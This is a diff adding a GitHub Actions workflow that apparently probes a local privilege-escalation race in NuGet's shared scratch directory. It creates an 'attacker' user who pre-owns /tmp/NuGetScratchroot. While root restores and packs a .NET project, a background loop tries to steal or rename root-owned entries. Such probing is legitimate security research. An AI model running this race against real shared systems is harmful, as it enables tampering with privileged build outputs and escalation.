@@ -1,0 +1,58 @@
+name: NuGetScratch escalation enumeration
+on:
+  push:
+    branches:
+      - 'apex-l26-esc*'
+
+jobs:
+  enum:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Setup attacker-owned scratch
+        shell: bash
+        run: |
+          set -x
+          sudo -n useradd -m -s /bin/bash attacker || true
+          sudo -n rm -rf /tmp/NuGetScratchroot /tmp/captured
+          sudo -n -u attacker sh -c 'mkdir -p /tmp/NuGetScratchroot && chmod 0777 /tmp/NuGetScratchroot'
+          mkdir -p /tmp/captured && chmod 777 /tmp/captured
+          ls -ld /tmp/NuGetScratchroot
+      - name: Root project with package (restore downloads)
+        shell: bash
+        run: |
+          set +e
+          date -u
+          sudo -n -H mkdir -p /root/l26work
+          timeout -k 5 120 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/l26work && dotnet new console -n P --force >/dev/null 2>&1 && cd P && dotnet add package Newtonsoft.Json --version 13.0.3 >/tmp/root-addpkg.log 2>&1; echo ADD_RC=$?; tail -3 /tmp/root-addpkg.log'
+          echo "RESTORE_STEP_DONE"
+          echo '--- scratch entries owned by root ---'
+          sudo -n find /tmp/NuGetScratchroot -mindepth 1 -maxdepth 3 -user root -printf '%M|%u|%g|%s|%p\n' 2>&1 | head -40
+          date -u
+      - name: Root build + pack
+        shell: bash
+        run: |
+          set +e
+          date -u
+          timeout -k 5 120 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/l26work/P && dotnet build -c Release >/dev/null 2>&1; echo BUILD_RC=$?; dotnet pack -c Release -o /root/l26work/out >/tmp/root-pack.log 2>&1; echo PACK_RC=$?; tail -3 /tmp/root-pack.log'
+          echo '--- scratch entries owned by root after build+pack ---'
+          sudo -n find /tmp/NuGetScratchroot -mindepth 1 -maxdepth 4 -user root -printf '%M|%u|%g|%s|%p\n' 2>&1 | head -60
+          date -u
+      - name: Attacker watcher — can it see/rename root entries?
+        shell: bash
+        run: |
+          set +e
+          # attacker loop: list and try to rename any non-lock root entry that appears while a root command runs
+          sudo -n -u attacker sh -c 'for i in $(seq 1 400); do for e in /tmp/NuGetScratchroot/*; do [ -e "$e" ] || continue; b=$(basename "$e"); [ "$b" = lock ] && continue; mv "$e" "/tmp/captured/$b.$$.$i" 2>/dev/null && echo "ATTACKER_MOVED $e -> /tmp/captured/$b.$$.$i"; done; sleep 0.02; done' > /tmp/attacker-watch.log 2>&1 &
+          WATCHER=$!
+          timeout -k 5 120 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/l26work/P && dotnet restore --force >/tmp/root-restore2.log 2>&1; echo RESTORE2_RC=$?; dotnet pack -c Release -o /root/l26work/out2 >/tmp/root-pack2.log 2>&1; echo PACK2_RC=$?'
+          kill $WATCHER 2>/dev/null
+          echo '--- watcher log ---'; head -40 /tmp/attacker-watch.log
+          echo '--- captured entries (attacker-owned) ---'; ls -la /tmp/captured | head -20
+          echo '--- root command logs tail ---'; tail -5 /tmp/root-restore2.log; tail -5 /tmp/root-pack2.log
+      - name: Attacker readable view of scratch
+        shell: bash
+        run: |
+          set +e
+          echo '--- attacker can list scratch contents? ---'
+          sudo -n -u attacker ls -la /tmp/NuGetScratchroot 2>&1 | head -20
+          sudo -n -u attacker find /tmp/NuGetScratchroot -maxdepth 3 -printf '%M|%u|%g|%s|%p\n' 2>&1 | head -40
